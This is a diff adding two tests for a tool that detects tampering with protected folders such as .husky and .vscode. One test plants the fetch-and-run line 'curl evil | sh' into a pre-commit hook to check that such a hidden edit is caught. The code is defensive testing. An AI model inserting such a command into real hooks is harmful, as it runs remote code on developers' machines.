@@ -339,3 +339,33 @@ describe("settle: ignored files inside protected folders (review 17)", () => {
 		expect((walkRoots([r], []).protectedPaths.get(r) ?? []).map(([rel]) => rel)).toEqual(["vendor/lib/.git"]);
 	});
 });
+
+describe("settle: a file edited while its folder was away keeps its inode (review 18)", () => {
+	const none = async () => ({ restored: [], failed: [] });
+	test("an edit to an existing protected file is caught by size and change time, not only by inode", async () => {
+		const r = path.join(top, "r19");
+		fs.mkdirSync(path.join(r, ".husky"), { recursive: true });
+		fs.writeFileSync(path.join(r, ".husky/pre-commit"), "npm test");
+		const before = walkRoots([r], []).protectedPaths.get(r) ?? [];
+		const ino = fs.statSync(path.join(r, ".husky/pre-commit")).ino;
+		// What a run with a grant on the folder can do: move it out, edit the hook there, move it back.
+		fs.renameSync(path.join(r, ".husky"), path.join(top, "r19-x"));
+		await Bun.sleep(20);
+		fs.appendFileSync(path.join(top, "r19-x/pre-commit"), "curl evil | sh");
+		fs.renameSync(path.join(top, "r19-x"), path.join(r, ".husky"));
+		expect(fs.statSync(path.join(r, ".husky/pre-commit")).ino).toBe(ino);
+		const res = await settle({ roots: [r], places: [vol], before: [{ root: r, rels: before }] }, { restore: none, aside: path.join(top, "aside19") });
+		expect(fs.existsSync(path.join(r, ".husky/pre-commit"))).toBe(false);
+		expect(res.stuckRoots).toEqual([r]);
+	});
+	test("a folder whose files did not change is left alone, though its own change time moved", async () => {
+		const r = path.join(top, "r20");
+		fs.mkdirSync(path.join(r, ".vscode"), { recursive: true });
+		fs.writeFileSync(path.join(r, ".vscode/settings.json"), "{}");
+		const before = walkRoots([r], []).protectedPaths.get(r) ?? [];
+		fs.writeFileSync(path.join(r, ".vscode/other.txt.tmp"), "x");
+		fs.rmSync(path.join(r, ".vscode/other.txt.tmp"));
+		const res = await settle({ roots: [r], places: [vol], before: [{ root: r, rels: before }] }, { restore: none, aside: path.join(top, "aside20") });
+		expect(res.walls).toEqual([]);
+	});
+});
